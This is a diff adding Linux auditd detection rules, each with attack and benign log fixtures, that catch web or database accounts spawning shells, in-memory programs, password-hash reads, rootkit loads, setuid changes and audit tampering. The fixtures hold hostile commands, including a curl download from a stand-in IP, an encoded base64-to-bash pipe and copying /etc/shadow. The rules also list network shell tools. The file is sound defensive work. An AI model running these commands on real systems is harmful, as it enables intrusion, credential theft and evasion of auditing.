@@ -1,0 +1,397 @@
+# What Linux's audit service records: who ran what, and what was asked of the
+# kernel. It needs the rules in packaging/agent/audit.rules on the host.
+title: Web server runs a shell or a tool to fetch files
+id: 25c7b74f-0d77-409a-a02e-13f83b5f6c80
+status: stable
+level: high
+description: >-
+  The account of a web server ran a shell, or a program that gets files from
+  elsewhere. That is the first thing done through a hole in a web application.
+  See what the site was asked at that moment, and what the shell ran after.
+tags: [attack.initial-access, attack.execution, attack.persistence, attack.t1190, attack.t1505.003, attack.t1059.004]
+falsepositives:
+  - An application that runs commands by design, such as one that converts pictures
+logsource:
+  product: linux
+  service: auditd
+detection:
+  account:
+    User: [www-data, apache, nginx, httpd, http, wwwrun, caddy, tomcat]
+  program:
+    Image|endswith: [/sh, /bash, /dash, /zsh, /ksh, /busybox, /nc, /ncat, /nc.openbsd, /nc.traditional, /socat, /curl, /wget, /wget2]
+  person:
+    user.audit.id|exists: true
+  condition: account and program and not person
+wardeon:
+  tests:
+    attack:
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=59 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=4294967295 uid=33 gid=33 euid=33 tty=pts1 ses=26 comm="dash" exe="/usr/bin/dash" subj=unconfined key="wardeon-service"␝SYSCALL=execve AUID="unset" UID="www-data" EUID="www-data"
+          type=EXECVE msg=audit(1798852887.405:177): argc=3 a0="sh" a1="-c" a2=69643B20756E616D65202D61
+          type=CWD msg=audit(1798852887.405:177): cwd="/srv"
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=59 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=4294967295 uid=33 gid=33 euid=33 tty=pts1 ses=26 comm="curl" exe="/usr/bin/curl" subj=unconfined key="wardeon-service"␝SYSCALL=execve AUID="unset" UID="www-data" EUID="www-data"
+          type=EXECVE msg=audit(1798852887.405:177): argc=4 a0="curl" a1="-o" a2="/tmp/x" a3="http://203.0.113.7/x"
+          type=CWD msg=audit(1798852887.405:177): cwd="/srv"
+    benign:
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=59 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=1000 uid=33 gid=33 euid=33 tty=pts1 ses=26 comm="dash" exe="/usr/bin/dash" subj=unconfined key="wardeon-command"␝SYSCALL=execve AUID="eve" UID="www-data" EUID="www-data"
+          type=EXECVE msg=audit(1798852887.405:177): argc=3 a0="sh" a1="-c" a2=706870206172746973616E206D696772617465
+          type=CWD msg=audit(1798852887.405:177): cwd="/srv"
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=59 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=4294967295 uid=33 gid=33 euid=33 tty=pts1 ses=26 comm="convert" exe="/usr/bin/convert" subj=unconfined key="wardeon-service"␝SYSCALL=execve AUID="unset" UID="www-data" EUID="www-data"
+          type=EXECVE msg=audit(1798852887.405:177): argc=3 a0="convert" a1="a.png" a2="b.jpg"
+          type=CWD msg=audit(1798852887.405:177): cwd="/srv"
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=59 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=4294967295 uid=114 gid=114 euid=114 tty=pts1 ses=26 comm="dash" exe="/usr/bin/dash" subj=unconfined key="wardeon-service"␝SYSCALL=execve AUID="unset" UID="postgres" EUID="postgres"
+          type=EXECVE msg=audit(1798852887.405:177): argc=3 a0="sh" a1="-c" a2="gzip"
+          type=CWD msg=audit(1798852887.405:177): cwd="/srv"
+---
+title: Database server runs a shell
+id: 59d36036-df0a-4cb6-a235-d9ad1925038c
+status: stable
+level: high
+description: >-
+  The account of a database ran a shell or a tool to fetch files. PostgreSQL
+  can be told to run commands by whoever has an administrator of it, and that
+  is how miners get onto servers through a weak password.
+tags: [attack.execution, attack.t1059.004, attack.t1190]
+falsepositives:
+  - Archiving and backups set up in the database itself, such as archive_command
+logsource:
+  product: linux
+  service: auditd
+detection:
+  account:
+    User: [postgres, mysql, mariadb, redis, valkey, mongodb, mongod, elasticsearch, opensearch, clickhouse, mssql]
+  program:
+    Image|endswith: [/sh, /bash, /dash, /busybox, /nc, /ncat, /nc.openbsd, /socat, /curl, /wget, /wget2]
+  archive:
+    CommandLine|contains: [pgbackrest, wal-g, barman, pg_probackup, /usr/share/postgresql-common/, 'test ! -f', '/pg_wal/', 'cp pg_wal/']
+  person:
+    user.audit.id|exists: true
+  condition: account and program and not archive and not person
+wardeon:
+  tests:
+    attack:
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=59 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=4294967295 uid=114 gid=114 euid=114 tty=pts1 ses=26 comm="dash" exe="/usr/bin/dash" subj=unconfined key="wardeon-service"␝SYSCALL=execve AUID="unset" UID="postgres" EUID="postgres"
+          type=EXECVE msg=audit(1798852887.405:177): argc=3 a0="sh" a1="-c" a2=6563686F206157513D207C20626173653634202D64207C2062617368
+          type=CWD msg=audit(1798852887.405:177): cwd="/srv"
+    benign:
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=59 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=4294967295 uid=114 gid=114 euid=114 tty=pts1 ses=26 comm="dash" exe="/usr/bin/dash" subj=unconfined key="wardeon-service"␝SYSCALL=execve AUID="unset" UID="postgres" EUID="postgres"
+          type=EXECVE msg=audit(1798852887.405:177): argc=3 a0="sh" a1="-c" a2=70676261636B72657374202D2D7374616E7A613D6D61696E20617263686976652D707573682070675F77616C2F30303031
+          type=CWD msg=audit(1798852887.405:177): cwd="/srv"
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=59 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=1000 uid=114 gid=114 euid=114 tty=pts1 ses=26 comm="bash" exe="/usr/bin/bash" subj=unconfined key="wardeon-command"␝SYSCALL=execve AUID="eve" UID="postgres" EUID="postgres"
+          type=EXECVE msg=audit(1798852887.405:177): argc=1 a0="-bash"
+          type=CWD msg=audit(1798852887.405:177): cwd="/srv"
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=59 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=4294967295 uid=114 gid=114 euid=114 tty=pts1 ses=26 comm="postgres" exe="/usr/lib/postgresql/16/bin/postgres" subj=unconfined key="wardeon-service"␝SYSCALL=execve AUID="unset" UID="postgres" EUID="postgres"
+          type=EXECVE msg=audit(1798852887.405:177): argc=3 a0="postgres" a1="-D" a2="/var/lib"
+          type=CWD msg=audit(1798852887.405:177): cwd="/srv"
+---
+title: Program run that is in no file
+id: 7f3ad48c-cec9-4ac5-9c0e-5e448b1ea787
+status: stable
+level: critical
+description: >-
+  A program was started out of memory, so there is no file of it to find or to
+  check. Few programs do so and much malware does. Cut the host off and take a
+  copy of the process (/proc/PID/exe) before it ends.
+tags: [attack.defense-evasion, attack.t1620]
+falsepositives:
+  - runc, which starts containers from a copy of itself in memory
+logsource:
+  product: linux
+  service: auditd
+detection:
+  memory:
+    Image|startswith: ['/memfd:', 'memfd:']
+  containers:
+    Image|startswith: ['/memfd:runc_cloned', '/memfd:crun_cloned', 'memfd:runc_cloned']
+  condition: memory and not containers
+wardeon:
+  tests:
+    attack:
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=59 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=1000 uid=1000 gid=1000 euid=1000 tty=pts1 ses=26 comm="3" exe=2F6D656D66643A6576696C202864656C6574656429 subj=unconfined key="wardeon-command"␝SYSCALL=execve AUID="eve" UID="eve" EUID="eve"
+          type=EXECVE msg=audit(1798852887.405:177): argc=2 a0="kworker" a1="x"
+          type=CWD msg=audit(1798852887.405:177): cwd="/srv"
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=59 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=4294967295 uid=33 gid=33 euid=33 tty=pts1 ses=26 comm="3" exe=2F6D656D66643A202864656C6574656429 subj=unconfined key="wardeon-service"␝SYSCALL=execve AUID="unset" UID="www-data" EUID="www-data"
+          type=EXECVE msg=audit(1798852887.405:177): argc=1 a0="[kthreadd]"
+          type=CWD msg=audit(1798852887.405:177): cwd="/srv"
+    benign:
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=59 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=1000 uid=0 gid=0 euid=0 tty=pts1 ses=26 comm="3" exe=2F6D656D66643A72756E635F636C6F6E65643A2F70726F632F73656C662F657865202864656C6574656429 subj=unconfined key="wardeon-command"␝SYSCALL=execve AUID="eve" UID="root" EUID="root"
+          type=EXECVE msg=audit(1798852887.405:177): argc=2 a0="runc" a1="init"
+          type=CWD msg=audit(1798852887.405:177): cwd="/srv"
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=59 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=1000 uid=1000 gid=1000 euid=1000 tty=pts1 ses=26 comm="id" exe="/usr/bin/id" subj=unconfined key="wardeon-command"␝SYSCALL=execve AUID="eve" UID="eve" EUID="eve"
+          type=EXECVE msg=audit(1798852887.405:177): argc=1 a0="id"
+          type=CWD msg=audit(1798852887.405:177): cwd="/srv"
+---
+title: Program run from a folder for temporary files
+id: aeb45b80-0c3b-4a78-90ee-73014a71216f
+status: stable
+level: medium
+description: >-
+  A program was started from a folder that anybody may write to. Attackers put
+  theirs there, as it is the one place that is always open. Look at what it is
+  and who put it there.
+tags: [attack.execution, attack.defense-evasion, attack.t1036.005]
+falsepositives:
+  - Installers and builds that unpack themselves there
+logsource:
+  product: linux
+  service: auditd
+detection:
+  folder:
+    Image|startswith: [/tmp/, /var/tmp/, /dev/shm/, /run/shm/, /var/www/, /run/lock/]
+  condition: folder
+wardeon:
+  tests:
+    attack:
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=59 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=1000 uid=1000 gid=1000 euid=1000 tty=pts1 ses=26 comm="id2" exe="/tmp/id2" subj=unconfined key="wardeon-command"␝SYSCALL=execve AUID="eve" UID="eve" EUID="eve"
+          type=EXECVE msg=audit(1798852887.405:177): argc=1 a0="/tmp/id2"
+          type=CWD msg=audit(1798852887.405:177): cwd="/srv"
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=59 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=4294967295 uid=33 gid=33 euid=33 tty=pts1 ses=26 comm="kworker" exe="/dev/shm/.x/kworker" subj=unconfined key="wardeon-service"␝SYSCALL=execve AUID="unset" UID="www-data" EUID="www-data"
+          type=EXECVE msg=audit(1798852887.405:177): argc=3 a0="./kworker" a1="-o" a2="pool"
+          type=CWD msg=audit(1798852887.405:177): cwd="/srv"
+    benign:
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=59 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=1000 uid=1000 gid=1000 euid=1000 tty=pts1 ses=26 comm="ls" exe="/usr/bin/ls" subj=unconfined key="wardeon-command"␝SYSCALL=execve AUID="eve" UID="eve" EUID="eve"
+          type=EXECVE msg=audit(1798852887.405:177): argc=2 a0="ls" a1="/tmp/"
+          type=CWD msg=audit(1798852887.405:177): cwd="/srv"
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=59 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=1000 uid=1000 gid=1000 euid=1000 tty=pts1 ses=26 comm="tool" exe="/opt/tmp/tool" subj=unconfined key="wardeon-command"␝SYSCALL=execve AUID="eve" UID="eve" EUID="eve"
+          type=EXECVE msg=audit(1798852887.405:177): argc=1 a0="/opt/tmp/tool"
+          type=CWD msg=audit(1798852887.405:177): cwd="/srv"
+---
+title: Somebody reads the hashes of passwords
+id: 47f47fc8-7976-409b-b444-226fdb44ae8f
+status: stable
+level: high
+description: >-
+  A command names the file with the hashes of all passwords of this host.
+  Whoever has it guesses them elsewhere, without a limit.
+tags: [attack.credential-access, attack.t1003.008]
+falsepositives:
+  - An administrator who looks at an account by hand
+logsource:
+  product: linux
+  service: auditd
+detection:
+  file:
+    CommandLine|contains: [/etc/shadow, /etc/gshadow, /var/lib/extrausers/shadow, /etc/master.passwd]
+  tool:
+    Image|endswith: [/cat, /cp, /dd, /less, /more, /head, /tail, /tac, /scp, /rsync, /tar, /base64, /xxd, /od, /strings, /grep, /awk, /gawk, /mawk, /sed, /nano, /vi, /vim.basic, /unshadow, /curl, /python3, /tee]
+  condition: file and tool
+wardeon:
+  tests:
+    attack:
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=59 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=1000 uid=0 gid=0 euid=0 tty=pts1 ses=26 comm="cat" exe="/usr/bin/cat" subj=unconfined key="wardeon-command"␝SYSCALL=execve AUID="eve" UID="root" EUID="root"
+          type=EXECVE msg=audit(1798852887.405:177): argc=2 a0="cat" a1="/etc/shadow"
+          type=CWD msg=audit(1798852887.405:177): cwd="/srv"
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=59 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=1000 uid=0 gid=0 euid=0 tty=pts1 ses=26 comm="cp" exe="/usr/bin/cp" subj=unconfined key="wardeon-command"␝SYSCALL=execve AUID="eve" UID="root" EUID="root"
+          type=EXECVE msg=audit(1798852887.405:177): argc=3 a0="cp" a1="/etc/shadow" a2="/tmp/s"
+          type=CWD msg=audit(1798852887.405:177): cwd="/srv"
+    benign:
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=59 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=1000 uid=0 gid=0 euid=0 tty=pts1 ses=26 comm="cat" exe="/usr/bin/cat" subj=unconfined key="wardeon-command"␝SYSCALL=execve AUID="eve" UID="root" EUID="root"
+          type=EXECVE msg=audit(1798852887.405:177): argc=2 a0="cat" a1="/etc/passwd"
+          type=CWD msg=audit(1798852887.405:177): cwd="/srv"
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=59 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=1000 uid=0 gid=0 euid=0 tty=pts1 ses=26 comm="chmod" exe="/usr/bin/chmod" subj=unconfined key="wardeon-command"␝SYSCALL=execve AUID="eve" UID="root" EUID="root"
+          type=EXECVE msg=audit(1798852887.405:177): argc=3 a0="chmod" a1="640" a2="/etc/shadow"
+          type=CWD msg=audit(1798852887.405:177): cwd="/srv"
+---
+title: Module of the kernel loaded by hand
+id: 595674ca-775f-4799-945a-3826777df079
+status: stable
+level: medium
+description: >-
+  Somebody who had logged in loaded a module into the kernel. A module can do
+  anything and hide anything, and rootkits are modules. Look at which one it
+  is and where its file came from.
+tags: [attack.persistence, attack.privilege-escalation, attack.t1547.006]
+falsepositives:
+  - Setting up a file system, a VPN or containers for the first time
+logsource:
+  product: linux
+  service: auditd
+detection:
+  load:
+    event.action: [init_module, finit_module]
+  worked:
+    event.outcome: success
+  person:
+    user.audit.id|exists: true
+  condition: load and worked and person
+wardeon:
+  tests:
+    attack:
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=313 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=1000 uid=0 gid=0 euid=0 tty=pts1 ses=26 comm="kmod" exe="/usr/bin/kmod" subj=unconfined key="wardeon-module"␝SYSCALL=finit_module AUID="eve" UID="root" EUID="root"
+          type=KERN_MODULE msg=audit(1798852887.405:177): name="diamorphine"
+    benign:
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=176 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=1000 uid=0 gid=0 euid=0 tty=pts1 ses=26 comm="kmod" exe="/usr/bin/kmod" subj=unconfined key="wardeon-module"␝SYSCALL=delete_module AUID="eve" UID="root" EUID="root"
+          type=KERN_MODULE msg=audit(1798852887.405:177): name="dummy"
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=313 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=4294967295 uid=0 gid=0 euid=0 tty=pts1 ses=26 comm="kmod" exe="/usr/bin/kmod" subj=unconfined key="wardeon-module"␝SYSCALL=finit_module AUID="unset" UID="root" EUID="root"
+          type=KERN_MODULE msg=audit(1798852887.405:177): name="nf_tables"
+---
+title: Another kernel is started from this one
+id: 2d384966-206f-46f3-b137-eca625839fd9
+status: stable
+level: high
+description: >-
+  A program loaded a kernel to start without the firmware, which then checks
+  nothing of it. Outside of crash dumps and some updates nobody does that.
+tags: [attack.defense-evasion, attack.persistence, attack.t1542]
+falsepositives:
+  - kdump, which has one ready for when the kernel crashes
+  - Updates with kexec-tools
+logsource:
+  product: linux
+  service: auditd
+detection:
+  load:
+    event.action: [kexec_load, kexec_file_load]
+  dump:
+    process.title|contains: ['kexec -p ', 'kexec --load-panic', ' -p -s ', ' -s -p ']
+  condition: load and not dump
+wardeon:
+  tests:
+    attack:
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=320 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=1000 uid=0 gid=0 euid=0 tty=pts1 ses=26 comm="kexec" exe="/usr/sbin/kexec" subj=unconfined key="wardeon-kexec"␝SYSCALL=kexec_file_load AUID="eve" UID="root" EUID="root"
+          type=PROCTITLE msg=audit(1798852887.405:177): proctitle=6B65786563002D6C002F746D702F766D6C696E757A
+    benign:
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=320 success=yes exit=0 items=2 ppid=2952 pid=3167 auid=4294967295 uid=0 gid=0 euid=0 tty=pts1 ses=26 comm="kexec" exe="/usr/sbin/kexec" subj=unconfined key="wardeon-kexec"␝SYSCALL=kexec_file_load AUID="unset" UID="root" EUID="root"
+          type=PROCTITLE msg=audit(1798852887.405:177): proctitle=2F7362696E2F6B65786563002D70002D73002F626F6F742F766D6C696E757A
+---
+title: A program takes hold of another one
+id: fc57d360-b957-47e0-bde7-dc3f751a77ad
+status: stable
+level: medium
+description: >-
+  A program attached itself to one that was running already, and can now read
+  its memory and change what it does. That is how passwords are taken from a
+  running program, and code is put into one.
+tags: [attack.credential-access, attack.defense-evasion, attack.privilege-escalation, attack.t1055.008, attack.t1003.007]
+falsepositives:
+  - A debugger, or strace, that an administrator uses
+logsource:
+  product: linux
+  service: auditd
+detection:
+  attach:
+    event.action: ptrace
+    auditd.data.a0: ['10', '4206']
+  worked:
+    event.outcome: success
+  reports:
+    Image|endswith: [/gcore, /systemd-coredump, /apport, /crashpad_handler]
+  condition: attach and worked and not reports
+wardeon:
+  tests:
+    attack:
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=101 success=yes exit=0 a0=4206 a1=387 a2=0 a3=0 items=2 ppid=2952 pid=3167 auid=1000 uid=0 gid=0 euid=0 tty=pts1 ses=26 comm="python3.12" exe="/usr/bin/python3.12" subj=unconfined key="wardeon-attach"␝SYSCALL=ptrace AUID="eve" UID="root" EUID="root"
+          type=OBJ_PID msg=audit(1798852887.405:177): opid=903 oauid=-1 ouid=0 oses=-1 ocomm="sshd"
+    benign:
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=101 success=yes exit=0 a0=18 a1=387 a2=0 a3=0 items=2 ppid=2952 pid=3167 auid=1000 uid=1000 gid=1000 euid=1000 tty=pts1 ses=26 comm="strace" exe="/usr/bin/strace" subj=unconfined key="wardeon-attach"␝SYSCALL=ptrace AUID="eve" UID="eve" EUID="eve"
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=101 success=yes exit=0 a0=10 a1=387 a2=0 a3=0 items=2 ppid=2952 pid=3167 auid=1000 uid=0 gid=0 euid=0 tty=pts1 ses=26 comm="apport" exe="/usr/share/apport/apport" subj=unconfined key="wardeon-attach"␝SYSCALL=ptrace AUID="eve" UID="root" EUID="root"
+---
+title: Program now runs as its owner for everybody
+id: 32149b7b-f6e1-4730-be6c-9bcac043f551
+status: stable
+level: high
+description: >-
+  Somebody set the bit that has a program run as its owner whoever starts it.
+  On a copy of a shell that is root for anybody, and an attacker leaves one to
+  come back. Take it off with chmod u-s, unless you know why it is there.
+tags: [attack.privilege-escalation, attack.persistence, attack.t1548.001]
+falsepositives:
+  - Installing software by hand that needs it
+logsource:
+  product: linux
+  service: auditd
+detection:
+  bit:
+    auditd.data.key: wardeon-setuid
+    SYSCALL: [chmod, fchmod, fchmodat, fchmodat2]
+  worked:
+    event.outcome: success
+  packages:
+    Image|endswith: [/dpkg, /rpm, /tar, /dnf, /dnf5, /yum, /apk, /pacman, /zypper, /dpkg-statoverride]
+  containers:
+    Image|endswith: [/dockerd, /containerd, /buildkitd, /podman, /buildah, /snapd]
+  condition: bit and worked and not packages and not containers
+wardeon:
+  tests:
+    attack:
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=268 success=yes exit=0 a0=ffffff9c a1=5917c20ce310 a2=9ed a3=0 items=2 ppid=2952 pid=3167 auid=1000 uid=0 gid=0 euid=0 tty=pts1 ses=26 comm="chmod" exe="/usr/bin/chmod" subj=unconfined key="wardeon-setuid"␝SYSCALL=fchmodat AUID="eve" UID="root" EUID="root"
+          type=PATH msg=audit(1798852887.405:177): item=0 name="/tmp/.x" inode=2 nametype=NORMAL
+    benign:
+      - audit: |
+          type=CONFIG_CHANGE msg=audit(1798852887.405:177): auid=1000 ses=26 subj=unconfined op=add_rule key="wardeon-setuid" list=4 res=1␝AUID="eve"
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=44 success=yes exit=1092 a0=4 a1=7ffd a2=444 a3=0 items=0 ppid=2952 pid=3167 auid=1000 uid=0 gid=0 euid=0 tty=pts1 ses=26 comm="auditctl" exe="/usr/sbin/auditctl" subj=unconfined key=(null)␝SYSCALL=sendto AUID="eve" UID="root" EUID="root"
+          type=SOCKADDR msg=audit(1798852887.405:177): saddr=100000000000000000000000
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=268 success=yes exit=0 a0=ffffff9c a1=1 a2=9ed a3=0 items=2 ppid=2952 pid=3167 auid=1000 uid=0 gid=0 euid=0 tty=pts1 ses=26 comm="dpkg" exe="/usr/bin/dpkg" subj=unconfined key="wardeon-setuid"␝SYSCALL=fchmodat AUID="eve" UID="root" EUID="root"
+          type=PATH msg=audit(1798852887.405:177): item=0 name="/usr/bin/sudo.dpkg-new" inode=2 nametype=NORMAL
+      - audit: |
+          type=SYSCALL msg=audit(1798852887.405:177): arch=c000003e syscall=268 success=yes exit=0 a0=ffffff9c a1=1 a2=1ed a3=0 items=2 ppid=2952 pid=3167 auid=1000 uid=0 gid=0 euid=0 tty=pts1 ses=26 comm="chmod" exe="/usr/bin/chmod" subj=unconfined key="mine"␝SYSCALL=fchmodat AUID="eve" UID="root" EUID="root"
+          type=PATH msg=audit(1798852887.405:177): item=0 name="/srv/run.sh" inode=2 nametype=NORMAL
+---
+title: Audit of the kernel turned off or changed
+id: cb0198a2-98b9-4cf4-b430-3c9ef24b7be0
+status: stable
+level: high
+description: >-
+  Somebody turned off the audit, or took rules out of it, so that from then on
+  what happens on this host is not recorded. If nobody of you did it, take it
+  as what comes before the attack.
+tags: [attack.defense-evasion, attack.t1562.012]
+falsepositives:
+  - A change to the rules that you make yourself
+logsource:
+  product: linux
+  service: auditd
+detection:
+  off:
+    auditd.message_type: CONFIG_CHANGE
+    auditd.data.audit_enabled: '0'
+  fewer:
+    auditd.message_type: CONFIG_CHANGE
+    auditd.data.op: remove_rule
+  person:
+    user.audit.id|exists: true
+  condition: (off or fewer) and person
+wardeon:
+  tests:
+    attack:
+      - audit: |
+          type=CONFIG_CHANGE msg=audit(1798852893.976:248): op=set audit_enabled=0 old=1 auid=1000 ses=26 subj=unconfined res=1
+      - audit: |
+          type=CONFIG_CHANGE msg=audit(1798852893.976:249): auid=1000 ses=26 subj=unconfined op=remove_rule key="wardeon-command" list=4 res=1
+    benign:
+      - audit: |
+          type=CONFIG_CHANGE msg=audit(1798852893.976:248): op=set audit_enabled=1 old=1 auid=4294967295 ses=4294967295 res=1
+      - audit: |
+          type=CONFIG_CHANGE msg=audit(1798852893.976:249): auid=1000 ses=26 op=add_rule key="wardeon-command" list=4 res=1
+      - audit: |
+          type=CONFIG_CHANGE msg=audit(1798852893.976:250): auid=4294967295 ses=4294967295 op=remove_rule key="wardeon-command" list=4 res=1
